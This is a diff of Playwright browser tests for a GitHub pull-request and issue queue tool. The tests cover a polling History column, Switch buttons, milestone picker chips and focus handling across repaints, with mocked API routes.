+// new. Minimised, nothing asks but the read after an Enter, and a prompt that
+// one finds flashes the ↺. On Playwright's clock.
+test('the History column reads again every five seconds while it is open, and marks what is new', { skip }, async () => {
+  const at = Date.now() - 60_000;
+  const prompt = (n, where = '') => ({ at: at + n, text: `prompt ${n}`, session: null, where });
+  let listing = { prompts: [prompt(0)], sessions: {}, read: at, skipped: 0, version: 'v0' };
+  const reads = [];
+  const p = await newPage({ clock: true, history: (r) => {
+    const body = r.request().postDataJSON();
+    reads.push(body);
+    return r.fulfill({ json: body?.have === listing.version
+      ? { enabled: true, unchanged: true, version: listing.version, read: at }
+      : { enabled: true, ...listing } });
+  } });
+  const more = (n, where) => { listing = { ...listing, prompts: [prompt(n, where), ...listing.prompts], version: `v${n}` }; };
+  const settled = async (n) => {
+    for (let i = 0; reads.length < n && i < 100; i++) await new Promise((r) => setTimeout(r, 20));
+    await new Promise((r) => setTimeout(r, 100));
+    return reads.length;
+  };
+  // Open by default, with no click.
+  await p.waitForSelector('#queue-history .item.history');
+  assert.equal(await p.locator('#queue-history-toggle').getAttribute('aria-pressed'), 'true');
+  let n = await settled(1);
+  await p.locator('#queue-history .item.history').evaluate((e) => { e.dataset.kept = 'yes'; });
+  await p.clock.fastForward(5000);
+  assert.equal(await settled(n + 1), n + 1, 'one read for five seconds');
+  assert.deepEqual(reads.at(-1), { have: 'v0' }, 'saying what is held');
+  assert.equal(await p.locator('#queue-history .item.history').getAttribute('data-kept'), 'yes', 'an unchanged read rebuilds nothing');
+  assert.equal(await p.locator('#queue-history .item.history.new').count(), 0);
+  n += 1;
+  more(1);
+  await p.clock.fastForward(5000);
+  await p.waitForSelector('#queue-history .item.history.new');
+  assert.deepEqual(await p.locator('#queue-history .item.history.new .text').allInnerTexts(), ['prompt 1'], 'only the one that arrived');
+  // A second prompt a second later, through the read after an Enter, adds to
+  // what is tinted: the first keeps the rest of its three seconds.
+  more(2);
+  await p.locator('#term-host textarea').press('Enter');
+  await p.clock.fastForward(1000);
+  await p.waitForSelector('#queue-history .item.history.new >> text=prompt 2');
+  assert.deepEqual(await p.locator('#queue-history .item.history.new .text').allInnerTexts(), ['prompt 2', 'prompt 1'],
+    'the first prompt is still tinted after the second arrives');
+  // A key in the search box two seconds on rebuilds the row, which takes the
+  // tint up two seconds in rather than from the start.
+  await p.clock.fastForward(1000);
+  await p.locator('#queue-history-search').fill('prompt');
+  const delay = await p.locator('#queue-history .item.history.new', { hasText: 'prompt 1' }).evaluate((e) => parseFloat(e.style.animationDelay));
+  assert.ok(delay <= -2000 && delay > -3000, `the tint picks up where it had got to, not from the start: ${delay}ms`);
+  await p.locator('#queue-history-search').fill('');
+  n = await settled(n + 2);
+  // Minimised: the timer stops. The ↺ keeps its own time from what is held:
+  // no command was sent, so it is the age of the last prompt, and it moves.
+  await p.locator('#queue-history-toggle').click();
+  assert.equal(await p.locator('#queue-history-toggle').textContent(), '↺ 1m');
+  assert.match(await p.locator('#queue-history-toggle').getAttribute('title'), /\nLast prompt .+: prompt 2$/);
+  await p.clock.fastForward(60_000);
+  assert.equal(await p.locator('#queue-history-toggle').textContent(), '↺ 2m', 'the age moves');
+  assert.equal(await settled(n), n, 'with no reads while it is minimised');
+  // An Enter still has the file read, a second on. A worktree's prompt does
+  // not flash the button, whose label leaves it out; one from here does.
+  more(3, 'data/wt-1');
+  await p.locator('#term-host textarea').press('Enter');
+  await p.clock.fastForward(1000);
+  n = await settled(n + 1);
+  assert.equal(await p.locator('#queue-history-toggle.flash').count(), 0, 'no flash for a worktree prompt');
+  more(4);
+  await p.locator('#term-host textarea').press('Enter');
+  await p.clock.fastForward(1000);
+  await p.waitForSelector('#queue-history-toggle.flash');
+  n = await settled(n + 1);
+  // Opened once its moment has passed, the prompt that arrived minimised is
+  // not drawn as new: a tint painted into the hidden column would start only
+  // when the column was shown.
+  await p.clock.fastForward(5000);
+  assert.equal(await settled(n), n, 'still no reads while it is minimised');
+  // Open again, in a page out of view: nothing, until it is back.
+  await p.locator('#queue-history-toggle').click();
+  await p.waitForSelector('#queue-history .item.history >> text=prompt 4');
+  assert.equal(await p.locator('#queue-history .item.history.new').count(), 0, 'no tint for a prompt that arrived while minimised');
+  n = await settled(n + 1);
+  const view = (state) => p.evaluate((s) => {
+    Object.defineProperty(document, 'visibilityState', { configurable: true, get: () => s });
+    document.dispatchEvent(new Event('visibilitychange'));
+  }, state);
+  await view('hidden');
+  await p.clock.fastForward(20_000);
+  assert.equal(await settled(n), n, 'no reads while the page is hidden');
+  await view('visible');
+  assert.equal(await settled(n + 1), n + 1, 'and one on coming back');
+  await p.close();
+});
+
+// The read after an Enter cannot join a read already out: that one may have
+// looked at the file before the prompt was written. Here the timer's read is
+// held, answering what the file held when it was asked, and the Enter's read
+// comes due while it is out; the prompt still shows without waiting for the
+// next tick. The clock is paused, so that tick never comes on its own: on the
+// running clock it came four seconds later, and the test passed without the
+// fix.
+test('a History read out when an Enter is sent is followed by another', { skip }, async () => {
+  const at = Date.now() - 60_000;
+  const prompt = (n) => ({ at: at + n, text: `prompt ${n}`, session: null, where: '' });
+  let listing = { prompts: [prompt(0)], sessions: {}, read: at, skipped: 0, version: 'v0' };
+  // `true` holds the next read; the route then puts its resolver here.
+  let release = null;
+  const reads = [];
+  const p = await newPage({ clock: true, history: async (r) => {
+    const body = r.request().postDataJSON();
+    reads.push(body);
+    // What the file held when the read looked, whenever it answers.
+    const json = body?.have === listing.version
+      ? { enabled: true, unchanged: true, version: listing.version, read: at }
+      : { enabled: true, ...listing };
+    if (release) await new Promise((res) => { release = res; });
+    return r.fulfill({ json });
+  } });
+  await p.waitForSelector('#queue-history .item.history');
+  for (let i = 0; i < 100 && reads.length < 1; i++) await new Promise((r) => setTimeout(r, 20));
+  await new Promise((r) => setTimeout(r, 100));
+  await p.clock.pauseAt(await p.evaluate(() => Date.now() + 100));
+  const before = reads.length;
+  release = true;
+  await p.clock.fastForward(5000);
+  for (let i = 0; i < 100 && release === true; i++) await new Promise((r) => setTimeout(r, 20));
+  assert.notEqual(release, true, 'the timer\'s read is out and held');
+  listing = { ...listing, prompts: [prompt(1), ...listing.prompts], version: 'v1' };
+  await p.locator('#term-host textarea').press('Enter');
+  await p.clock.fastForward(1000);
+  const held = release;
+  release = null;
+  held();
+  await p.waitForSelector('#queue-history .item.history >> text=prompt 1', { timeout: 5000 });
+  assert.equal(reads.length, before + 2, 'the held read, then one more');
   await p.close();
 });
 
@@ -2300,7 +3321,7 @@ test('the last-prompt notice stays down when a prompt is sent before it is read'
   await p.waitForFunction(() => document.querySelector('#term-host textarea'));
   await p.locator('#term-host textarea').press('Enter');
   answer();
-  await p.waitForFunction(() => /History \(\d+\)/.test(document.querySelector('#queue-body .tab[data-tab="history"]')?.textContent ?? ''));
+  await p.waitForFunction(() => /^↺ (now|\d+[mhd])$/.test(document.querySelector('#queue-history-toggle')?.textContent ?? ''));
   await p.waitForTimeout(200);
   assert.equal(await p.locator('#notices > li[data-kind="last-prompt"]').count(), 0);
   await p.close();
@@ -2320,7 +3341,6 @@ test('▶ and ↓ on a history row that held a paste say the paste is missing', 
     return r.fulfill({ json: queue });
   });
   await p.waitForSelector('#notices > li[data-kind="last-prompt"]');
-  await p.locator('#queue-body .tab', { hasText: /^History/ }).click();
   const row = (text) => p.locator('#queue-body .item.history', { hasText: text }).locator('.actions button');
   const missing = '#notices > li[data-kind="paste-missing"]';
   await row('no paste').nth(0).click();
@@ -2399,6 +3419,77 @@ test('Deleted lists the most recently deleted first', { skip }, async () => {
   await fresh.locator('#queue-body .tab', { hasText: 'Deleted' }).click();
   assert.deepEqual(await fresh.locator('#queue-body .item .text').allTextContents(),
     ['deleted last', 'deleted first', 'never stamped']);
+  await fresh.close();
+});
+
+// A Local item about one of this repository's pull requests has the PRs tab's
+// Switch after its text, through the same route and under the same guard, and
+// `here` instead when it is the pull request on screen (#12 in the fixture).
+// An issue, another repository's pull request and a Completed item get neither.
+test('a Local item about a pull request has a Switch to it, disabled by uncommitted work', { skip }, async () => {
+  const fresh = await newPage();
+  const item = (text, extra) => ({ text, done: false, issue: null, repo: null, kind: null, deleted: false, ...extra });
+  const queue = [
+    item('Review the queue tabs', { issue: 30, kind: 'pull', issueUrl: `${REPO}/pull/30` }),
+    item('An older one, no link', { issue: 31, kind: 'pull' }),
+    item('The one on screen', { issue: 12, kind: 'pull', issueUrl: pr.url }),
+    item('Saved before links were', { issue: 12, kind: 'pull' }),
+    item('An issue', { issue: 58, kind: 'issue', issueUrl: `${REPO}/issues/58` }),
+    item('Someone else\'s', { issue: 5, kind: 'pull', repo: 'cli/cli', issueUrl: 'https://github.com/cli/cli/pull/5' }),
+    item('Done with it', { issue: 40, kind: 'pull', issueUrl: `${REPO}/pull/40`, done: true }),
+  ];
+  await fresh.route('**/api/queue', (r) => r.fulfill({ json: queue }));
+  await fresh.route('**/api/status', (r) => r.fulfill({ json: { ...status, queue } }));
+  await fresh.reload();
+  await fresh.waitForSelector('#queue-body .item');
+  const rowOf = (text) => fresh.locator('#queue-body .item', { has: fresh.locator('.text', { hasText: text }) });
+  assert.equal(await fresh.locator('#queue-body .item .pr-go').count(), 2, 'Switch on the two other pull requests only');
+  assert.equal(await rowOf('The one on screen').locator('.tag.here').count(), 1, 'the one on screen is here');
+  assert.equal(await rowOf('Saved before links were').locator('.tag.here').count(), 1, 'so is one without its link');
+  assert.equal(await rowOf('An older one').locator('.pr-go').getAttribute('title'), 'Check out #31 here');
+  const switched = [];
+  await fresh.route('**/api/pr/switch', (r) => { switched.push(r.request().postDataJSON()); return r.fulfill({ json: { ...status, queue } }); });
+  await rowOf('Review the queue tabs').locator('.pr-go').click();
+  await fresh.waitForFunction(() => document.querySelector('#notices > li[data-kind="switched"]')?.textContent.includes('Switched to'));
+  await rowOf('An older one').locator('.pr-go').click();
+  for (let i = 0; switched.length < 2 && i < 100; i++) await fresh.waitForTimeout(50);
+  assert.deepEqual(switched, [{ url: `${REPO}/pull/30` }, { number: 31 }], 'by its link, or by number without one');
+  // Uncommitted work disables it, as it does the PRs tab's, and committing it
+  // enables it again -- from the poll alone, which brings the same list and
+  // pull request: nothing else redraws the rows here.
+  const poll = async (dirtyFiles) => {
+    await fresh.route('**/api/status', (r) => r.fulfill({ json: { ...status, queue, dirtyFiles } }));
+    const polled = fresh.waitForResponse('**/api/status');
+    await fresh.evaluate(() => document.getElementById('pr-refresh').click());
+    await polled;
+  };
+  const go = rowOf('Review the queue tabs').locator('.pr-go');
+  await poll(['a.js']);
+  await fresh.waitForFunction(() => document.querySelector('#queue-body .item .pr-go')?.disabled, null, { timeout: 5000 });
+  assert.equal(await go.getAttribute('title'), 'Commit or stash your changes first');
+  await poll([]);
+  await fresh.waitForFunction(() => document.querySelector('#queue-body .item .pr-go')?.disabled === false, null, { timeout: 5000 });
+  assert.equal(await go.getAttribute('title'), 'Check out #30 here');
+  await fresh.locator('#queue-body .tab[data-tab="done"]').click();
+  await fresh.waitForSelector('#queue-body .item .text >> text=Done with it');
+  assert.equal(await fresh.locator('#queue-body .item .pr-go').count(), 0, 'nothing on Completed');
+  await fresh.close();
+});
+
+// In a fork-headed checkout the pull request on screen can be the parent
+// repository's, and its number names a different pull request here: a Local
+// item about this repository's #12 is not `here` while the parent's #12 is
+// on screen, and has a Switch to it.
+test('a Local item is `here` by its link, not its number', { skip }, async () => {
+  const fresh = await newPage();
+  const queue = [{ text: 'Our own twelve', done: false, issue: 12, repo: null, kind: 'pull', deleted: false, issueUrl: `${REPO}/pull/12` }];
+  const parents = { ...pr, url: 'https://github.com/upstream/heal-vlmd-AI-pipeline/pull/12' };
+  await fresh.route('**/api/queue', (r) => r.fulfill({ json: queue }));
+  await fresh.route('**/api/status', (r) => r.fulfill({ json: { ...status, queue, pr: parents } }));
+  await fresh.reload();
+  await fresh.waitForSelector('#queue-body .item .pr-go');
+  assert.equal(await fresh.locator('#queue-body .item .tag.here').count(), 0);
+  assert.equal(await fresh.locator('#queue-body .item .pr-go').getAttribute('title'), 'Check out #12 here');
   await fresh.close();
 });
 
@@ -2493,7 +3584,7 @@ test('a scroll back to where the clamp left a tab is the user\'s', { skip }, asy
 
 // A tab's controls stay at the top of the list as the groups scroll under
 // them: the Issues tab's search here, which is in the same row the PRs and
-// History tabs have. The box is the row's first control, so a search typed
+// History column have. The box is the row's first control, so a search typed
 // after a scroll lands in a box that is on screen.
 test('the Issues tab\'s search stays in sight as its groups scroll', { skip }, async () => {
   const { fresh } = await issuesPage();
@@ -2826,17 +3917,21 @@ test('the Issues tab groups the repository\'s open issues by milestone in rank o
     'm:none|No milestone (1) to triage|open|1',
     'm:2|v0.1 (1) due 17 days ago|closed|1', 'm:1|v1.0 (1) 2 PRs 1 merged due 5 days ago|closed|1', 'm:4|Needed soon (0)|closed|0',
     'm:3|Not urgent (1)|closed|1']);
-  // No milestone is marked as the pile to triage: its line in the text's own
-  // colour, not the dim of a milestone's, with a badge.
+  // No milestone is marked as the pile to triage by its badge alone.
   assert.equal(await fresh.locator('[data-group="m:none"].untriaged summary .triage').textContent(), 'to triage');
-  const tint = (sel) => fresh.locator(sel).evaluate((e) => getComputedStyle(e).color);
-  assert.notEqual(await tint('[data-group="m:none"] summary'), await tint('[data-group="m:3"] summary'), 'brighter than a milestone line');
   assert.equal(await fresh.locator('#queue-body .fold.untriaged').count(), 1, 'and nothing else is');
+  // Every group's name, No milestone's too, is bold and larger than the rest
+  // of its line, so the groups stand out among the rows.
+  const face = async (sel) => [await styleOf(fresh, sel, 'font-weight'), await styleOf(fresh, sel, 'font-size')];
+  for (const g of ['m:none', 'm:3']) {
+    assert.deepEqual(await face(`[data-group="${g}"] summary .group-name`), ['600', '14px'], g);
+    assert.deepEqual(await face(`[data-group="${g}"] summary .count`), ['400', '12px'], g);
+  }
   // The count is a badge right after the title, then the pull requests open
   // on the milestone, the pie of what GitHub has merged or closed of all of
   // it, the pull requests merged, and the due date, in full on hover.
   const v1 = fresh.locator('[data-group="m:1"] summary h3');
-  assert.deepEqual(await v1.evaluate((e) => [...e.children].map((c) => c.className)), ['', 'count', 'other-kind', 'breakdown', 'merged', 'due overdue']);
+  assert.deepEqual(await v1.evaluate((e) => [...e.children].map((c) => c.className)), ['group-name', 'count', 'other-kind', 'breakdown', 'merged', 'due overdue']);
   assert.equal(await v1.locator('.count').textContent(), '1');
   assert.equal(await v1.locator('.count').getAttribute('title'), '1 open issue listed');
   // The pie is a button to the breakdown, its figure the tooltip.
@@ -2967,7 +4062,7 @@ test('the listing landing keeps the search box\'s focus and what is typed in it'
   await fresh.close();
 });
 
-// The Issues tab has the row the PRs and History tabs have: the search, ⟳,
+// The Issues tab has the row the PRs tab and the History column have: the search, ⟳,
 // and under the groups when the listing was read, `updating…` while a read is out.
 test('the Issues tab says when it was read, and ⟳ reads again', { skip }, async () => {
   const { fresh } = await issuesPage();
@@ -3216,6 +4311,24 @@ const dropRow = (page, sel, type, number) => page.evaluate(([sel, type, number])
 }, [sel, type, number]);
 const ISSUE_DRAG = 'application/x-prcoder-issue';
 const PULL_DRAG = 'application/x-prcoder-pull';
+
+// A row moved in the queue changes what is on two milestones, as the viewer's
+// own move does: the viewer reads what it shows again from GitHub, and the
+// line's pie its counts, rather than showing the lists from before the move.
+test('a move in the Issues tab reads the milestone viewer\'s list and the milestones again', { skip }, async () => {
+  const { fresh } = await issuesPage();
+  await fresh.waitForSelector(`${ML}[data-listed]`);
+  await openViewer(fresh);
+  await fresh.waitForSelector('#pr-body .ms-row');
+  await fresh.route('**/api/issue/milestone', (r) => r.fulfill({ json: { ok: true } }));
+  const freshRead = (path) => (r) => r.url().endsWith(path) && r.postDataJSON()?.fresh === true;
+  const view = fresh.waitForRequest(freshRead('/api/milestone'), { timeout: 5000 });
+  const list = fresh.waitForRequest(freshRead('/api/milestones'), { timeout: 5000 });
+  assert.equal(await dropRow(fresh, '[data-group="m:3"] summary', ISSUE_DRAG, 58), true);
+  await Promise.all([view, list]);
+  assert.deepEqual(fresh.milestoneAsks.at(-1), { number: null, fresh: true }, 'what the viewer shows, read again');
+  await fresh.close();
+});
 
 // The one write the Issues tab makes: a row dragged onto a group, or its
 // milestone picked in the opened row. The route is mocked; the move is the POST
@@ -3598,6 +4711,22 @@ const pullGroupsOf = (p) => p.$$eval('#queue-body .fold.milestone', (gs) => gs.m
   return `${g.dataset.group}|${line.textContent.replace(/\s+/g, ' ').trim()}|${g.open ? 'open' : 'closed'}|${[...g.querySelectorAll('.item')].map((i) => i.dataset.pull).join(',')}`;
 }));
 
+// A row's milestone chip (pullMilestone in queue.js): every row's opens the
+// one picker, `pull-milestone`, which the row pressed last holds.
+const chipOf = (n) => `.item[data-pull="${n}"] .pull-ms`;
+const PULL_POP = popOf('pull-milestone');
+const openChip = async (p, n) => {
+  await p.locator(chipOf(n)).click();
+  await p.waitForSelector(`${PULL_POP}:popover-open`);
+};
+/** The open list as it reads: a suggestion's label, then each row's text. */
+const chipRows = (p) => p.$$eval(`${PULL_POP} .picker-group-label, ${PULL_POP} [role=option]`, (els) => els.map((e) => (
+  e.matches('[role=option]') ? `${e.querySelector('.picker-text').textContent}${e.getAttribute('aria-disabled') ? ' [off]' : ''}${e.getAttribute('aria-current') ? ' [on]' : ''}` : `(${e.textContent})`)));
+const pickChip = async (p, n, key) => {
+  await openChip(p, n);
+  await p.locator(`${PULL_POP} [role=option][data-key="${key}"]`).click();
+};
+
 /**
  * A page on the PRs tab with `listing` answered, counting what the route was
  * asked: the page's own `false` as it opens, then the visit's `true` when the
@@ -3721,7 +4850,7 @@ test('the PRs tab groups the open pull requests by milestone, smallest first, wi
   assert.equal(await twelve.getAttribute('aria-current'), 'true');
   assert.deepEqual(await twenty.locator('.size, .pr-merge, .pr-review, .who, .tag.new').allTextContents(), ['conflicts', 'approved', 'XS', 'new', 'copilot']);
   assert.equal(await twenty.locator('.pr-merge').evaluate((m) => getComputedStyle(m).backgroundColor), 'rgba(0, 0, 0, 0)', 'conflicts is coloured text, not a badge');
-  const due = await fresh.locator('[data-group="p:1"] .due').evaluate((d) => { const s = getComputedStyle(d); return { backgroundColor: s.backgroundColor, borderTopLeftRadius: s.borderTopLeftRadius }; });
+  const due = await fresh.locator('[data-group="p:1"] summary .due').evaluate((d) => { const s = getComputedStyle(d); return { backgroundColor: s.backgroundColor, borderTopLeftRadius: s.borderTopLeftRadius }; });
   assert.notEqual(due.backgroundColor, 'rgba(0, 0, 0, 0)', 'an overdue milestone is a badge');
   assert.ok(parseFloat(due.borderTopLeftRadius) >= 9, `and a round one, ${due.borderTopLeftRadius}`);
   assert.equal(await twenty.locator('.size').getAttribute('class'), 'size xs', 'the band is its class, for the colour');
@@ -3729,6 +4858,19 @@ test('the PRs tab groups the open pull requests by milestone, smallest first, wi
   assert.equal(await twenty.locator('.pr-go').isDisabled(), false);
   // Switch sits after the title and its stack line, in sight; only ▶ and ↓ wait on hover.
   assert.equal(await twenty.locator('.text + .pr-stack + .pr-go').count(), 1, 'Switch follows the title and the stack line');
+  // Then the row's milestone, as a chip: Switch once, nothing to open, and no
+  // second link to GitHub.
+  assert.equal(await twenty.locator('.pr-go + .pull-ms').count(), 1, 'the milestone chip follows Switch');
+  assert.equal(await twelve.locator('.tag.here + .pull-ms').count(), 1, 'and `here` on the one on screen');
+  assert.equal(await fresh.locator('#queue-body .pull-groups').locator('.disclose, .issue-body, .open-issue, select.milestone').count(), 0, 'a row does not open');
+  assert.equal(await twenty.locator('.pr-go').count(), 1);
+  // By milestone the group's line names it, so a dated one's chip is when it
+  // is due, with the title on hover; the one on none says so, in the triage yellow.
+  assert.equal(await twenty.locator('.pull-ms .picker-value').textContent(), 'due 5 days ago');
+  assert.match(await twenty.locator('.pull-ms').getAttribute('title'), /^v1\.0, .*2026.*\. Move #20 to another milestone$/);
+  assert.equal(await twenty.locator('.pull-ms').getAttribute('aria-label'), 'milestone of pull request #20, v1.0: due 5 days ago');
+  assert.equal(await twenty.locator('.pull-ms .picker-detail').count(), 0);
+  assert.equal(await styleOf(fresh, chipOf(20), 'color'), await styleOf(fresh, '.item[data-pull="20"] .pr-merge', 'color'), 'overdue is the red conflicts is');
   assert.equal(await twenty.locator('.actions .pr-go').count(), 0);
   assert.equal(await twenty.locator('.pr-go').evaluate((b) => getComputedStyle(b).opacity), '1');
   assert.equal(await twenty.locator('.actions').evaluate((a) => getComputedStyle(a).opacity), '0', '▶ and ↓ still wait on hover');
@@ -3768,16 +4910,18 @@ test('the PRs tab groups the open pull requests by milestone, smallest first, wi
   assert.equal(await fresh.locator('#queue-body .fold.milestone').count(), 0);
   const listed = () => fresh.locator('#queue-body .item.pull').evaluateAll((ls) => ls.map((l) => `${l.dataset.pull}:${l.style.getPropertyValue('--depth')}`));
   assert.deepEqual(await listed(), ['30:0', '12:0', '20:0']);
+  // With no group's line to say it, the chip is the title and then the date.
+  assert.equal(await fresh.locator(`${chipOf(12)} .picker-value`).textContent(), 'v1.0');
+  assert.equal(await fresh.locator(`${chipOf(12)} .picker-detail`).textContent(), 'due 5 days ago');
+  assert.equal(await fresh.locator(chipOf(12)).getAttribute('aria-label'), 'milestone of pull request #12: v1.0, due 5 days ago');
+  assert.equal(await fresh.locator(`${chipOf(30)}.untriaged .picker-value`).textContent(), 'No milestone');
   // By stack: one list in the switcher's order, #20 a step in under #12, the
-  // one it is built on, without a stack line (the indent says it), and its
-  // opened body stepped in with it.
+  // one it is built on, without a stack line (the indent says it).
   await fresh.locator('#queue-body select.pull-group').selectOption('stack');
   assert.deepEqual(await listed(), ['30:0', '12:0', '20:1']);
   assert.equal(await fresh.locator('.item[data-pull="20"] .pr-stack').count(), 0, 'no stack line at a depth');
   assert.equal(await fresh.locator('.item[data-pull="12"] .pr-stack').count(), 1, 'a root keeps its line');
   assert.equal(await fresh.locator('.item[data-pull="20"]').evaluate((l) => getComputedStyle(l).marginLeft), '16px');
-  await fresh.locator('.item[data-pull="20"] .disclose').click();
-  assert.equal(await fresh.locator('.item[data-pull="20"] + .issue-body').evaluate((l) => getComputedStyle(l).marginLeft), '16px');
   await fresh.reload();
   await fresh.waitForSelector('#queue-body .tab[data-tab="local"]');
   await fresh.locator('#queue-body .tab[data-tab="pulls"]').click();
@@ -3820,9 +4964,7 @@ test('a move made while the pull requests are being read is read again after', {
   await fresh.route('**/api/pull/milestone', (r) => r.fulfill({ json: { ok: true } }));
   await fresh.locator('#queue-body .pull-reload').click();
   await fresh.waitForFunction(() => document.querySelector('#queue-body .pull-note')?.textContent.includes('updating'));
-  await fresh.locator('.item[data-pull="30"] .disclose').click();
-  await fresh.locator('[data-group="p:none"] .issue-body select.milestone').selectOption('Needed soon');
-  await fresh.locator('[data-group="p:none"] .move-to button').click();
+  await pickChip(fresh, 30, '4');
   await fresh.waitForTimeout(200);
   assert.deepEqual(reads, [true], 'nothing new while the first is out');
   release();
@@ -3877,10 +5019,9 @@ test('a pull request\'s grip moves it, and its link\'s drag does not', { skip: s
 
 // As on the Issues tab, but for Switch: focus on it holds nothing, so the row
 // can say `here` once the checkout's poll lands.
-test('a pull request listing landing with a row\'s select or drag in use waits, and focus on Switch does not hold it', { skip }, async () => {
+test('a pull request listing landing with a row\'s drag in use waits, and one landing with its milestone list open or the focus on Switch does not', { skip }, async () => {
   const { fresh } = await pullsPage(PULLS, { stale: false });
   const retitled = (tag) => ({ ...PULLS, read: NOW, pulls: PULLS.pulls.map((p) => ({ ...p, title: `${p.title} ${tag}` })) });
-  await fresh.locator('.item[data-pull="30"] .disclose').click();
   const title = fresh.locator('.item[data-pull="30"] .text');
   const land = async (tag) => {
     await fresh.route('**/api/pulls', (r) => r.fulfill({ json: retitled(tag) }));
@@ -3890,16 +5031,25 @@ test('a pull request listing landing with a row\'s select or drag in use waits, 
     await fresh.evaluate(() => new Promise((res) => setTimeout(res, 50)));
   };
   const held = (sel) => fresh.evaluate((s) => { window.held = document.querySelector(s); }, sel);
-  const select = '[data-group="p:none"] .move-to select';
 
-  // Focus in the select: same element, old title, until it leaves.
-  await fresh.locator(select).focus();
-  await held(select);
+  // The chip's list open: the listing is drawn under it, since the list is on
+  // <body>, and the list stays open with the caret in its search field. An
+  // issue row's select holds the repaint back; this does not need to.
+  await openChip(fresh, 30);
+  await fresh.locator(`${PULL_POP} .picker-search`).fill('need');
   await land('one');
-  assert.equal(await fresh.evaluate(() => window.held.isConnected), true);
-  assert.ok(!(await title.textContent()).endsWith('one'));
-  await fresh.evaluate(() => document.activeElement.blur());
-  await fresh.waitForFunction(() => document.querySelector('.item[data-pull="30"] .text').textContent.endsWith('one'));
+  assert.ok((await title.textContent()).endsWith('one'));
+  assert.equal(await fresh.locator(`${PULL_POP}:popover-open`).count(), 1, 'still open');
+  assert.equal(await fresh.evaluate(() => document.activeElement.className), 'picker-search');
+  assert.deepEqual(await chipRows(fresh), ['Needed soon']);
+  assert.equal(await fresh.locator(chipOf(30)).getAttribute('aria-expanded'), 'true', 'on the chip drawn since');
+  // A search that leaves the row out takes the list with it.
+  await fresh.keyboard.press('Escape');
+  await openChip(fresh, 30);
+  await fresh.locator('#queue-pull-search').evaluate((b) => { b.value = 'copilot'; b.dispatchEvent(new Event('input', { bubbles: true })); });
+  await fresh.waitForFunction((sel) => !document.querySelector(`${sel}:popover-open`), PULL_POP);
+  await fresh.locator('#queue-pull-search').fill('');
+  await fresh.evaluate(() => document.activeElement?.blur());
 
   // Nor does a poll that brings news repaint the tab under its order or
   // grouping select, which would close the select mid-choice.
@@ -3917,9 +5067,30 @@ test('a pull request listing landing with a row\'s select or drag in use waits, 
   }
 
   // Focus on Switch holds nothing.
-  await fresh.locator('[data-group="p:none"] .issue-ways .pr-go').focus();
+  await fresh.locator('.item[data-pull="30"] .pr-go').focus();
   await land('two');
   assert.ok((await title.textContent()).endsWith('two'));
+  await fresh.evaluate(() => document.activeElement?.blur());
+
+  // Nor does focus on a chip that is not the picker's, and the repaint hands
+  // the focus to that row's new chip: on <body> it was lost, and ↓ did nothing.
+  // #20 is in v1.0, folded until opened, and opened only once its toggle
+  // event is in: the <details> opens at the click, but the fold is kept open
+  // across a repaint by that event, which comes a task later, and a listing
+  // landing before it drew the group folded and the chip unfocusable. #30
+  // holds the picker.
+  const toggled = fresh.evaluate(() => new Promise((res) => document.querySelector('[data-group="p:1"]').addEventListener('toggle', res, { once: true })));
+  await fresh.locator('[data-group="p:1"] summary .count').click();
+  await toggled;
+  await fresh.locator(chipOf(20)).focus();
+  await held(chipOf(20));
+  await land('focus');
+  assert.ok((await title.textContent()).endsWith('focus'));
+  assert.equal(await fresh.evaluate(() => window.held.isConnected), false, 'the chip was drawn again');
+  assert.equal(await fresh.evaluate((s) => document.activeElement === document.querySelector(s), chipOf(20)), true, 'and its new one has the focus');
+  await fresh.keyboard.press('ArrowDown');
+  await fresh.waitForSelector(`${PULL_POP}:popover-open`);
+  await fresh.keyboard.press('Escape');
   await fresh.evaluate(() => document.activeElement?.blur());
 
   // A drag: the row stays until its dragend, whose event needs the row there.
@@ -4016,7 +5187,7 @@ test('a milestone\'s pie opens a breakdown of its counts, which Escape and a sec
   await fresh.close();
 });
 
-test('searching the pull requests narrows the rows and counts them, and a row opens to its description with Switch and the milestone', { skip }, async () => {
+test('searching the pull requests narrows the rows and counts them, and a row\'s chip lists the milestones it can go to', { skip }, async () => {
   const { fresh, typed } = await pullsPage();
   const search = fresh.locator('#queue-pull-search');
   await search.fill('copilot');
@@ -4029,19 +5200,25 @@ test('searching the pull requests narrows the rows and counts them, and a row op
   assert.equal(await fresh.evaluate(() => document.activeElement.id), 'queue-pull-search', 'the box keeps its focus');
   await search.fill('');
   assert.equal(await fresh.locator('#queue-body .tab[data-tab="pulls"]').textContent(), 'PRs (3)');
-  // ▸ opens the milestone select, Switch and Open on GitHub, and not the
-  // description: that is read on GitHub. Nor the issues it closes, which the
-  // row itself carries.
+  // The chip opens none and every open milestone in rank, each with when it
+  // is due, the row's own marked; and the list is one picker, which goes to
+  // whichever row's chip was pressed last.
   const twelve = fresh.locator('.item[data-pull="12"]');
   await fresh.locator('[data-group="p:1"] summary .count').click();
-  await twelve.locator('.disclose').click();
-  const body = fresh.locator('[data-group="p:1"] .issue-body');
-  assert.equal(await body.locator('.task, .empty, .pull-closes').count(), 0);
-  assert.equal((await body.textContent()).includes('The first paragraph of twelve.'), false);
-  assert.deepEqual(await body.locator('select.milestone option').allTextContents(), ['No milestone', 'v1.0', 'Needed soon', 'Not urgent']);
-  assert.equal(await body.locator('select.milestone').inputValue(), 'v1.0');
-  assert.equal(await body.locator('.pr-go').count(), 0, 'on screen: no Switch here either');
-  assert.equal(await body.locator('.open-issue').getAttribute('href'), pr.url);
+  await openChip(fresh, 12);
+  assert.deepEqual(await chipRows(fresh), ['No milestone', 'v1.0 [on]', 'Needed soon', 'Not urgent']);
+  assert.equal(await fresh.locator(`${PULL_POP} [data-key="1"] .picker-detail`).textContent(), 'due 5 days ago');
+  await fresh.keyboard.press('Escape');
+  assert.equal(await fresh.evaluate(() => document.activeElement.closest('.item')?.dataset.pull), '12', 'Escape hands the focus back to the chip');
+  // A pull request usually belongs where the issue it closes is: that
+  // milestone is the top row, under which issue is there.
+  await openChip(fresh, 30);
+  assert.deepEqual(await chipRows(fresh), ['(where #5 is)', 'Not urgent', 'No milestone [on]', 'v1.0', 'Needed soon']);
+  await fresh.locator(`${PULL_POP} .picker-search`).fill('#5');
+  assert.deepEqual(await chipRows(fresh), ['Not urgent'], 'found by the issue too');
+  await fresh.keyboard.press('Escape');
+  assert.equal(await fresh.locator('button[data-picker="pull-milestone"]').count(), 1, 'one picker, on one row');
+  assert.equal(await fresh.locator(`${chipOf(30)}[data-picker]`).count(), 1);
   // ▶ types the title with its link, unsent; ↓ copies it into Local as a pull request.
